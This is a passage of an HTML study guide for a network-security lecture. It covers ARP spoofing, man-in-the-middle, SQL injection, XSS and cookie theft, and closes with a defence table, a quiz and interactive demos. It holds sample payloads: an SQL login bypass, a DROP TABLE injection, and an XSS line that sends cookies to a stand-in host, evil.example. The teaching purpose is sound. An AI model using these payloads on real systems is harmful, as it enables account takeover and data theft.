+<marker id="mR1" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker>
+<marker id="mR1b" viewBox="0 0 10 10" refX="1" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M10,0 L0,5 L10,10 z" class="arrhead"/></marker>
+<marker id="mR2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<ellipse cx="90" cy="70" rx="65" ry="35" class="bx"/><text x="90" y="75" text-anchor="middle">Internet</text>
+<line x1="155" y1="70" x2="230" y2="70" class="ln"/>
+<rect x="230" y="35" width="170" height="72" rx="8" class="bxg"/>
+<text x="315" y="56" text-anchor="middle" font-size="12.5" font-weight="700">Default gateway</text>
+<text x="315" y="74" text-anchor="middle" font-size="12.5">192.168.0.1</text>
+<text x="315" y="92" text-anchor="middle" font-size="12.5">A8:66:12:34:56:78</text>
+<line x1="120" y1="175" x2="690" y2="175" class="lnd"/>
+<line x1="300" y1="107" x2="300" y2="175" class="lnd"/>
+<circle cx="580" cy="245" r="28" class="bxa"/><text x="580" y="250" text-anchor="middle" font-weight="700">H1</text>
+<line x1="580" y1="175" x2="580" y2="217" class="lnd"/>
+<line x1="140" y1="162" x2="680" y2="162" class="arr" marker-start="url(#mR1b)" marker-end="url(#mR1)"/>
+<text x="490" y="140" text-anchor="middle" font-size="12" class="halo">① ARP request, broadcast to FF:FF:FF:FF:FF:FF:</text>
+<text x="490" y="155" text-anchor="middle" font-size="12" class="halo">“Tell me the MAC address of 192.168.0.1”</text>
+<path d="M330 107 V195 H545 V217" class="arr2" marker-end="url(#mR2)"/>
+<text x="330" y="225" text-anchor="middle" font-size="12" class="halo">② ARP reply, unicast to H1:</text>
+<text x="330" y="241" text-anchor="middle" font-size="12" class="halo">“MAC address for 192.168.0.1 is A8:66:12:34:56:78”</text>
+</svg>
+<figcaption>Page 16: normal ARP resolution of the default gateway.</figcaption>
+</figure>
+<p>Walking through page 16:</p>
+<ol>
+<li>H1 wants to send a packet to some Internet host. The destination is not on its subnet, so the packet must go to the <b>default gateway, 192.168.0.1</b>. To put it in an Ethernet frame, H1 needs the gateway's <b>MAC</b>.</li>
+<li>H1 <b>broadcasts</b> an ARP request (destination MAC FF:FF:FF:FF:FF:FF, so every host on the LAN receives it): <em>"Tell me the MAC address of 192.168.0.1."</em></li>
+<li>The gateway recognises its own IP and <b>unicasts</b> a reply: <em>"MAC address for 192.168.0.1 is A8:66:12:34:56:78."</em></li>
+<li>H1 stores the mapping in its <b>ARP cache</b> (see it with <code>arp -a</code> or <code>ip neigh</code>) for a few minutes and sends all Internet-bound frames to A8:66:12:34:56:78.</li>
+</ol>
+<div class="box extra"><span class="lbl">Beyond the slide: why ARP can be spoofed</span>
+<ul>
+<li><b>No authentication.</b> Nothing in an ARP reply proves the sender really owns that IP. Any host can claim any IP.</li>
+<li><b>Stateless / trusting.</b> Many implementations accept a reply even if they never sent a request (an unsolicited or "gratuitous" ARP), and update the cache entry with whichever reply arrived last.</li>
+<li><b>Broadcast requests.</b> Every host on the LAN, including an attacker, sees who is asking for whom, and can race to answer.</li>
+</ul></div>
+</section>
+
+<section id="arp2">
+<h2>20. ARP spoofing (2/2): the fake default gateway <span class="pg">p. 17</span></h2>
+<figure>
+<svg viewBox="0 0 720 330" role="img" aria-label="H2 fake gateway sends forged ARP reply; H1 sends Internet traffic to H2">
+<defs>
+<marker id="mT2" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead2"/></marker></defs>
+<ellipse cx="90" cy="70" rx="65" ry="35" class="bx"/><text x="90" y="75" text-anchor="middle">Internet</text>
+<line x1="155" y1="70" x2="230" y2="70" class="ln"/>
+<rect x="230" y="35" width="170" height="72" rx="8" class="bxg"/>
+<text x="315" y="56" text-anchor="middle" font-size="12.5" font-weight="700">Default gateway</text>
+<text x="315" y="74" text-anchor="middle" font-size="12.5">192.168.0.1</text>
+<text x="315" y="92" text-anchor="middle" font-size="12.5">A8:66:12:34:56:78</text>
+<line x1="120" y1="175" x2="690" y2="175" class="lnd"/>
+<line x1="315" y1="107" x2="315" y2="175" class="lnd"/>
+<circle cx="250" cy="245" r="28" class="bxo"/><text x="250" y="250" text-anchor="middle" font-weight="700">H2</text>
+<line x1="250" y1="175" x2="250" y2="217" class="lnd"/>
+<text x="205" y="232" text-anchor="end" font-size="12" font-weight="700">Fake default gateway</text>
+<text x="205" y="249" text-anchor="end" font-size="12">192.168.0.X</text>
+<text x="205" y="266" text-anchor="end" font-size="12" class="hl">AA:BB:CC:12:34:56</text>
+<circle cx="580" cy="245" r="28" class="bxa"/><text x="580" y="250" text-anchor="middle" font-weight="700">H1</text>
+<line x1="580" y1="175" x2="580" y2="217" class="lnd"/>
+<path d="M272 225 V195 H560 V217" class="arr2" marker-end="url(#mT2)"/>
+<line x1="555" y1="160" x2="258" y2="160" class="thr" marker-end="url(#mT2)"/>
+<text x="420" y="150" text-anchor="middle" font-size="12" class="halo">④ H1's Internet-bound frames → AA:BB:CC:12:34:56 (H2)</text>
+<text x="360" y="300" text-anchor="middle" font-size="12">③ forged ARP reply from H2: “192.168.0.1 is at <tspan class="hl">AA:BB:CC:12:34:56</tspan>”</text>
+<text x="360" y="318" text-anchor="middle" font-size="12">H1: “OK. My packet will reach the Internet through AA:BB:CC:12:34:56”</text>
+</svg>
+<figcaption>Page 17: H2 poisons H1's ARP cache and becomes H1's "gateway".</figcaption>
+</figure>
+<p>Page 17 adds an attacker <b>H2</b> on the same LAN, labelled <b>Fake Default Gateway, 192.168.0.X, AA:BB:CC:12:34:56</b>. (Its own IP does not matter, hence "X". What matters is the MAC it advertises.)</p>
+<ol>
+<li>H1 broadcasts "Who has 192.168.0.1?" as before. H2 sees the broadcast too.</li>
+<li>H2 sends a <b>forged ARP reply</b> to H1: "192.168.0.1 is at <b>AA:BB:CC:12:34:56</b>". H2 either replies faster than the real gateway, or keeps sending unsolicited replies every few seconds so that its entry is always the most recent.</li>
+<li>H1 believes it and updates its cache. H1's speech bubble on the slide says: <em>"OK. My packet will reach the Internet through AA:BB:CC:12:34:56."</em></li>
+<li>From then on, every frame H1 sends to the Internet goes to H2's MAC, so the switch delivers it to <b>H2</b>.</li>
+</ol>
+<div class="tablewrap"><table>
+<tr><th>H1's ARP cache</th><th>IP</th><th>MAC</th></tr>
+<tr><td>Before (p. 16)</td><td>192.168.0.1</td><td>A8:66:12:34:56:78 (real gateway)</td></tr>
+<tr><td>After poisoning (p. 17)</td><td>192.168.0.1</td><td><b style="color:var(--accent2)">AA:BB:CC:12:34:56</b> (H2)</td></tr>
+</table></div>
+<p>What H2 can do with the traffic it now receives:</p>
+<ul>
+<li><b>Drop it</b>: H1 loses Internet access, a DoS.</li>
+<li><b>Read it and forward it</b> to the real gateway (A8:66:…): H1 notices nothing, while H2 records every unencrypted password, cookie and message. This is <b>man-in-the-middle</b> (§21).</li>
+<li><b>Modify it</b> before forwarding: inject content or redirect downloads.</li>
+</ul>
+<p>To see both directions, H2 also poisons the <em>gateway's</em> cache ("H1's IP is at AA:BB:CC:…"), so replies from the Internet also pass through H2.</p>
+<div class="box note"><span class="lbl">Slide detail</span>
+On p. 17 the grey bubble next to the arrow from H2 says "MAC address for 192.168.0.1 is <b>A8:66:12:34:56:78</b>". That is the <em>real</em> gateway's MAC, apparently copied from the previous slide. For the attack to work, H2's forged reply must say <b>AA:BB:CC:12:34:56</b>, which is what H1's bubble ("…through AA:BB:CC:12:34:56") shows it believed.</div>
+<div class="box extra"><span class="lbl">Beyond the slide: scope and defences</span>
+ARP is never routed, so ARP spoofing only works <b>inside the attacker's own broadcast domain</b> (same LAN/VLAN or Wi-Fi network), e.g. on public Wi-Fi. Defences: <b>Dynamic ARP Inspection</b> on managed switches (checks ARP replies against the DHCP-snooping table of valid IP↔MAC↔port bindings), static ARP entries for the gateway, port security, tools such as <code>arpwatch</code> that alert when a MAC↔IP mapping changes, and end-to-end encryption (HTTPS/SSH/VPN) so that intercepted traffic cannot be read.</div>
+</section>
+
+<section id="mitm">
+<h2>21. Man-in-the-middle (MITM) <span class="pg">p. 12</span></h2>
+<p>The slide only lists the name. In a MITM attack the attacker <b>secretly sits between two parties</b> who believe they are talking directly to each other. The attacker relays their messages and can <b>eavesdrop</b> (breaking confidentiality), <b>alter</b> messages (breaking integrity), or <b>impersonate</b> either side.</p>
+<figure>
+<svg viewBox="0 0 720 150" role="img" aria-label="Alice and Bob believe they talk directly but traffic flows through Mallory">
+<defs><marker id="mM" viewBox="0 0 10 10" refX="9" refY="5" markerWidth="7" markerHeight="7" orient="auto"><path d="M0,0 L10,5 L0,10 z" class="arrhead"/></marker></defs>
+<rect x="30" y="50" width="140" height="56" rx="8" class="bxa"/><text x="100" y="83" text-anchor="middle" font-weight="700">H1 (client)</text>
+<rect x="540" y="50" width="170" height="56" rx="8" class="bxg"/><text x="625" y="83" text-anchor="middle" font-weight="700">Gateway / server</text>
+<rect x="290" y="50" width="140" height="56" rx="8" class="bxo"/><text x="360" y="76" text-anchor="middle" font-weight="700">Attacker</text><text x="360" y="94" text-anchor="middle" font-size="12">reads / modifies</text>
+<line x1="170" y1="78" x2="287" y2="78" class="arr" marker-end="url(#mM)"/>
+<line x1="430" y1="78" x2="537" y2="78" class="arr" marker-end="url(#mM)"/>
+<path d="M100 50 C200 5, 520 5, 620 50" class="thr"/>
+<text x="360" y="20" text-anchor="middle" font-size="12" class="muted halo">what both ends think is happening</text>
+<text x="360" y="135" text-anchor="middle" font-size="12" class="muted">what actually happens</text>
+</svg>
+</figure>
+<p>MITM describes a <b>position</b> the attacker is in. Different techniques put them there:</p>
+<ul>
+<li><b>ARP spoofing</b> on a LAN (§20), the deck's example;</li>
+<li>a <b>rogue Wi-Fi access point</b> ("Free_Airport_WiFi");</li>
+<li><b>DNS spoofing</b>: forged DNS answers send the victim to the attacker's IP;</li>
+<li><b>route hijacking</b> (e.g. bogus BGP announcements) at Internet scale.</li>
+</ul>
+<p><b>Defence:</b> because getting into the path is often easy, the main defence is <b>end-to-end cryptography with authentication</b>. With TLS (HTTPS) and proper certificate checking, or SSH host keys, the attacker in the middle sees only ciphertext and cannot impersonate the server without its private key.</p>
+</section>
+
+<!-- ============ PART E ============ -->
+<h2 class="part-title">Part E — Wrap-up</h2>
+
+<section id="summary">
+<h2>22. Intermediate summary <span class="pg">p. 18</span></h2>
+<div class="box slide"><span class="lbl">Slide</span><p style="font-size:20px;margin:4px 0">Don't try this in public.<br>They are offence!!</p></div>
+<p>All the techniques above (scanning, password cracking, spoofing, ARP poisoning, exploiting overflows) are <b>offences</b> when used against systems you are not authorised to test. Most countries have computer-misuse laws covering them; in India this is the Information Technology Act, 2000. Port scanning or ARP spoofing a campus or café network is not a harmless experiment.</p>
+<p>The lecture demo itself was run inside a <b>virtual machine</b> (<code>kotaro@kotaro-virtual-machine</code> in the terminal screenshots). That is the right way to practise: your own VMs, an isolated lab network, or legal practice platforms and CTFs.</p>
+</section>
+
+<section id="other">
+<h2>23. Many other attacks <span class="pg">p. 19</span></h2>
+<div class="box slide"><span class="lbl">Slide</span><ul><li>SQL Injection</li><li>Cross-Site Scripting</li><li>Stealing Cookies</li></ul></div>
+<div class="box note"><span class="lbl">Slide typo</span>"SQL Ingection" → <em>SQL Injection</em>.</div>
+<p>These are <b>application-layer (web)</b> attacks. Like the buffer overflow, they come from <b>mixing untrusted data with code</b>.</p>
+
+<h3>SQL injection</h3>
+<p>A web app builds a database query by pasting user input into SQL text:</p>
+<pre><code>query = "SELECT * FROM users WHERE name='" + user + "' AND pass='" + pw + "'";</code></pre>
+<p>If the attacker types the password <code>' OR '1'='1</code>, the query becomes</p>
+<pre><code>SELECT * FROM users WHERE name='admin' AND pass='' OR '1'='1'</code></pre>
+<p>Because <code>AND</code> binds tighter than <code>OR</code>, the condition is always true, so the login succeeds without the password. With other inputs the attacker can dump tables or delete data (<code>'; DROP TABLE users; --</code>). <b>Fix:</b> parameterised queries / prepared statements, which send the input as <em>data</em> so it is never parsed as SQL. Also run the database account with least privilege.</p>
+
+<h3>Cross-site scripting (XSS)</h3>
+<p>The attacker gets their own JavaScript into a page that <b>other users</b> view, e.g. by posting a comment containing <code>&lt;script&gt;…&lt;/script&gt;</code> that the site displays without escaping. The victim's browser runs the script <b>as if it came from the trusted site</b>, with full access to that site's page and cookies. There are three types: <em>stored</em> (saved on the server, as in the comment example), <em>reflected</em> (bounced back from a crafted link's parameters) and <em>DOM-based</em> (caused by client-side JS). <b>Fix:</b> escape/encode all output, validate input, and use a Content-Security-Policy.</p>
+
+<h3>Stealing cookies</h3>
+<p>HTTP is stateless. After you log in, the site gives your browser a <b>session cookie</b>, and every later request presents it as proof of identity. Whoever holds the cookie <b>is you</b> to the server, with no password needed. This is <b>session hijacking</b>. Ways to steal one:</p>
+<ul>
+<li><b>XSS</b>: <code>&lt;script&gt;new Image().src="https://evil.example/?c="+document.cookie&lt;/script&gt;</code> sends the victim's cookies to the attacker.</li>
+<li><b>Sniffing / MITM</b> (§20–21) on unencrypted HTTP.</li>
+<li>Malware / Trojans on the victim's machine.</li>
+</ul>
+<p><b>Fix:</b> cookie flags <code>HttpOnly</code> (JavaScript cannot read it), <code>Secure</code> (only sent over HTTPS), <code>SameSite</code>; HTTPS everywhere; short session lifetimes and re-authentication for sensitive actions.</p>
+</section>
+
+<section id="done">
+<h2>24. Done! — prevent, detect, mitigate: where? <span class="pg">p. 20</span></h2>
+<div class="box slide"><span class="lbl">Slide (closing questions)</span>
+<b>How do you prevent, detect or mitigate these attacks?</b><br>
+<b>Where in the network do you implement these countermeasures?</b></div>
+<p>The deck ends with these two questions for you to think about. The three verbs mean different things:</p>
+<ul>
+<li><b>Prevent</b>: stop the attack from succeeding at all (e.g. bounds checking, ingress filtering).</li>
+<li><b>Detect</b>: notice that it is happening or has happened (IDS alerts, log monitoring, arpwatch).</li>
+<li><b>Mitigate</b>: limit the damage when prevention fails (encryption makes intercepted data useless; segmentation limits a worm's spread; rate limiting absorbs floods).</li>
+</ul>
+<p>"Where" matters because each attack works at a particular layer and location, and the countermeasure has to be placed where it can see the attack:</p>
+<div class="tablewrap"><table>
+<tr><th>Attack</th><th>Prevent</th><th>Detect</th><th>Mitigate</th><th>Where</th></tr>
+<tr><td>Reconnaissance</td><td>Close unused ports/services (finger, telnet); block ICMP/scans at the edge; no DNS zone transfers</td><td>IDS scan detection, firewall logs</td><td>Hide versions in banners; honeypots</td><td>Network edge firewall; hosts</td></tr>
+<tr><td>Viruses, worms, Trojans</td><td>Patching, least privilege, don't run untrusted software, email/web filtering</td><td>Antivirus/EDR (signatures + behaviour), IDS for worm scanning traffic</td><td>Isolate infected hosts; network segmentation (VLANs, internal firewalls); backups</td><td>Hosts; mail/web gateways; internal network</td></tr>
+<tr><td>Password cracking</td><td>Long passwords, MFA, lockout/rate limits, salted slow hashes, encrypted login protocols</td><td>Failed-login monitoring (e.g. fail2ban)</td><td>Forced resets, session revocation</td><td>Auth servers, hosts, applications</td></tr>
+<tr><td>Buffer overflow</td><td>Bounds-checked code / memory-safe languages; code review, fuzzing</td><td>Stack canaries (abort on corruption), crash monitoring, IPS signatures</td><td>NX/DEP, ASLR, running services as non-root, sandboxing</td><td>In the host / software itself (the network can only help with IPS)</td></tr>
+<tr><td>SYN / ping floods, DDoS</td><td>SYN cookies, disabling open reflectors (DNS/NTP)</td><td>Traffic-volume anomaly detection</td><td>Rate limiting, upstream scrubbing/CDN, blackholing</td><td>ISP / upstream, network edge, server</td></tr>
+<tr><td>IP spoofing</td><td>Ingress/egress filtering (BCP 38), uRPF; never trust IP alone, use cryptographic auth (IPsec/TLS); random TCP ISNs</td><td>Packets with internal source addresses arriving from outside</td><td>Strong auth limits what a spoofed packet can do</td><td>Edge routers (campus and ISP)</td></tr>
+<tr><td>ARP spoofing</td><td>Dynamic ARP Inspection + DHCP snooping, static ARP for the gateway, port security, 802.1X</td><td>arpwatch, IDS (MAC↔IP changes)</td><td>End-to-end encryption (TLS, SSH, VPN)</td><td>LAN access switches (layer 2); hosts</td></tr>
+<tr><td>Man-in-the-middle</td><td>TLS with certificate validation, HSTS, SSH host-key checking, VPN</td><td>Certificate warnings, unexpected key changes</td><td>Encryption makes intercepted data useless</td><td>End hosts / applications (end-to-end)</td></tr>
+<tr><td>SQL injection, XSS, cookie theft</td><td>Prepared statements, output encoding, CSP, HttpOnly/Secure/SameSite cookies, HTTPS</td><td>WAF and application logs</td><td>Least-privilege DB accounts, short sessions</td><td>Web application, database, browser</td></tr>
+</table></div>
+<div class="box extra"><span class="lbl">Defence in depth</span>
+No single location can stop everything. A firewall cannot see a buffer overflow inside an allowed HTTPS connection, and host antivirus cannot stop a flood that fills the access link. Practical security therefore uses <b>layers</b>: ISP edge → organisation edge firewall/IPS → internal segmentation → LAN switch protections → hardened host → secure application → end-to-end encryption. An attack that gets past one layer should be stopped or noticed by another.</div>
+</section>
+
+<section id="quiz">
+<h2>25. Self-test</h2>
+<details><summary>Name the three classes of attacks and give a tool or example for each.</summary>
+Reconnaissance (ping, nmap, nslookup, finger, telnet, sniffer, tcpdump); Access (password exploitation, misconfigured or unmanaged services, privilege escalation); Denial of Service (TCP SYN flood, ping flood, buffer overflow crash).</details>
+<details><summary>Virus vs worm vs Trojan: what is the key difference?</summary>
+A virus needs a host file and human action to spread. A worm is standalone and spreads itself over the network. A Trojan does not replicate and relies on tricking the user into installing a program that looks harmless.</details>
+<details><summary>In the demo, how many bytes did <code>strcpy</code> write, and how many overflowed?</summary>
+24 characters + 1 NUL = 25 bytes into an 8-byte buffer, so 17 bytes overflowed (8 into padding, 8 into <code>c</code>, 1 NUL past <code>c</code> at 0x7428).</details>
+<details><summary>Why was <code>a</code> unaffected while <code>c</code> was overwritten?</summary>
+<code>a</code> is at a lower address (0x7400) than <code>b</code> (0x7410). <code>strcpy</code> writes toward higher addresses, so it reaches <code>c</code> (0x7420) and never <code>a</code>.</details>
+<details><summary>Why does <code>b</code> print 24 characters though it is only 8 bytes long?</summary>
+<code>printf("%s")</code> reads from <code>b</code>'s start until it finds a NUL byte. The first NUL after 0x7410 is at 0x7428, 24 bytes later.</details>
+<details><summary>How does a buffer overflow become remote code execution?</summary>
+The input overflows a stack buffer up to the saved return address and replaces it with a pointer to attacker-supplied code (also in the input). When the function returns, the CPU jumps to that code. Canaries, NX and ASLR are the usual defences.</details>
+<details><summary>In IP spoofing, why doesn't the attacker receive the reply? Which attacks still work?</summary>
+The server replies to the forged source address, and Internet routing delivers it to the real owner of that address. One-way attacks (floods, single UDP datagrams, reflection/amplification) still work. Full TCP sessions need the server's ISN, which the attacker never sees.</details>
+<details><summary>In the A/B/C network diagram, what does "NO!" correspond to, and why is B called the "attacking victim"?</summary>
+"NO!" is C's TCP RST to a SYN-ACK it never asked for. B is tricked into sending traffic to C, so it is both a victim (deceived) and, as C sees it, the attacker. This is the basis of reflection attacks.</details>
+<details><summary>Why does ARP spoofing only work on the local network, and what does the attacker gain?</summary>
+ARP messages are link-layer broadcasts and are never routed beyond the LAN/VLAN. By poisoning the victim's cache entry for the gateway, the attacker receives all of the victim's off-LAN traffic and can drop it (DoS), read it, or modify and forward it (MITM).</details>
+<details><summary>Which countermeasures belong on a LAN switch, and which on an edge router?</summary>
+LAN switch: Dynamic ARP Inspection, DHCP snooping, port security, 802.1X (against ARP spoofing and rogue devices). Edge router: ingress/egress filtering / uRPF (against IP spoofing), ACLs, rate limiting (against floods).</details>
+</section>
+
+</main>
+</div>
+
+<script>
+(function(){
+  var root=document.documentElement, btn=document.getElementById('themebtn');
+  try{var saved=localStorage.getItem('ch8-theme'); if(saved) root.setAttribute('data-theme',saved);}catch(e){}
+  btn.addEventListener('click',function(){
+    var cur=root.getAttribute('data-theme');
+    if(!cur){cur=window.matchMedia('(prefers-color-scheme: dark)').matches?'dark':'light';}
+    var next=cur==='dark'?'light':'dark';
+    root.setAttribute('data-theme',next);
+    try{localStorage.setItem('ch8-theme',next);}catch(e){}
+  });
+  document.addEventListener('DOMContentLoaded',function(){
+    if(window.renderMathInElement){
+      renderMathInElement(document.body,{delimiters:[{left:'\\[',right:'\\]',display:true},{left:'\\(',right:'\\)',display:false}],throwOnError:false});
+    }
+  });
+
+  /* ---------- memory model ---------- */
+  var SIZE=48, B=16;
+  function initMem(){
+    var m=new Array(SIZE).fill(null);
+    function put(off,s){for(var i=0;i<s.length;i++) m[off+i]=s[i];}
+    put(0,['0','1','2','3','4','5','6','\0']);
+    put(16,['W','I','N','D','O','W','S','\0']);
+    put(32,['A','B','C','D','E','F','G','\0']);
+    return m;
+  }
+  function region(i){return i<8?'ca':(i>=16&&i<24)?'cb':(i>=32&&i<40)?'cc':'pad';}
+  function esc(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+  function shown(v){return v===null?'·':v==='\0'?'\\0':esc(v);}
+  function table(m,written){
+    var h='<table class="memtbl"><tr><th>Address</th>';
+    for(var c=0;c<16;c++) h+='<th>'+c.toString(16).toUpperCase()+'</th>';
+    h+='</tr>';
+    for(var r=0;r<3;r++){
+      h+='<tr><th>'+(0x7400+r*16).toString(16)+'</th>';
+      for(var c2=0;c2<16;c2++){
+        var i=r*16+c2, cls=region(i);
+        if(written&&written[i]) cls+=(i>=16&&i<24)?' w':' ovf';
+        h+='<td class="'+cls+'">'+shown(m[i])+'</td>';
+      }
+      h+='</tr>';
+    }
+    return h+'</table>';
+  }
+  function cstr(m,off){
+    var s='';
+    for(var i=off;i<SIZE;i++){
+      if(m[i]===null) return s+'<garbage…>';
+      if(m[i]==='\0') return s;
+      s+=m[i];
+    }
+    return s+'<keeps reading past 0x742F…>';
+  }
+  function run(src){
+    var m=initMem(), w=new Array(SIZE).fill(false), chars=Array.from(src).concat(['\0']), beyond=0;
+    chars.forEach(function(ch,k){var i=B+k; if(i<SIZE){m[i]=ch; w[i]=true;} else beyond++;});
+    return {m:m,w:w,n:chars.length,beyond:beyond};
+  }
+  // static before/after for slides
+  document.getElementById('memBefore').innerHTML=table(initMem(),null);
+  var slide=run('00000000abcdefgh11111111');
+  document.getElementById('memAfter').innerHTML=table(slide.m,slide.w);
+
+  var inp=document.getElementById('simIn');
+  function sim(){
+    var r=run(inp.value), init=initMem();
+    document.getElementById('simMem').innerHTML=table(r.m,r.w);
+    var out='BEFORE a[]='+cstr(init,0)+', 0x7400\nBEFORE b[]='+cstr(init,16)+', 0x7410\nBEFORE c[]='+cstr(init,32)+', 0x7420\n'+
+      'AFTER  a[]='+cstr(r.m,0)+'\nAFTER  b[]='+cstr(r.m,16)+'\nAFTER  c[]='+cstr(r.m,32);
+    document.getElementById('simOut').textContent=out;
+    var over=r.n-8, note='strcpy wrote '+(r.n-1)+' chars + 1 NUL = '+r.n+' bytes into the 8-byte buffer b. ';
+    note+= over>0 ? 'Overflow: '+over+' byte'+(over>1?'s':'')+' written outside b.' : 'Fits — no overflow.';
+    if(r.beyond>0) note+=' '+r.beyond+' byte'+(r.beyond>1?'s':'')+' went past 0x742F (not shown). On a real stack that is where saved registers and the return address live — expect a crash or "stack smashing detected".';
+    var el=document.getElementById('simNote'); el.textContent=note; el.className=over>0?'out err':'out';
+  }
+  inp.addEventListener('input',sim);
+  document.querySelectorAll('.btnrow button').forEach(function(b){b.addEventListener('click',function(){inp.value=b.getAttribute('data-s'); sim();});});
+  sim();
+
+  /* ---------- brute-force calculator ---------- */
+  function fmt(sec){
+    if(!isFinite(sec)) return '∞';
+    var units=[['years',31557600],['days',86400],['hours',3600],['minutes',60],['seconds',1]];
+    if(sec<1) return (sec*1000).toPrecision(3)+' ms';
+    for(var i=0;i<units.length;i++){
+      if(sec>=units[i][1]){
+        var v=sec/units[i][1];
+        return (v>=1e6?v.toExponential(2):v.toLocaleString(undefined,{maximumFractionDigits:1}))+' '+units[i][0];
+      }
+    }
+  }
+  function pw(){
+    var N=+document.getElementById('pwN').value, L=Math.max(1,Math.min(30,+document.getElementById('pwL').value||1)), R=+document.getElementById('pwR').value;
+    var space=Math.pow(N,L);
+    var sp=space<1e15?space.toLocaleString():space.toExponential(3);
+    document.getElementById('pwOut').innerHTML='Search space N<sup>L</sup> = '+N+'<sup>'+L+'</sup> = <b>'+sp+'</b> passwords.<br>Worst case: <b>'+fmt(space/R)+'</b> &nbsp;·&nbsp; Average (half the space): <b>'+fmt(space/(2*R))+'</b>';
+  }
+  ['pwN','pwL','pwR'].forEach(function(id){document.getElementById(id).addEventListener('input',pw);document.getElementById(id).addEventListener('change',pw);});
+  pw();
+})();
+</script>
+</body>
+</html>
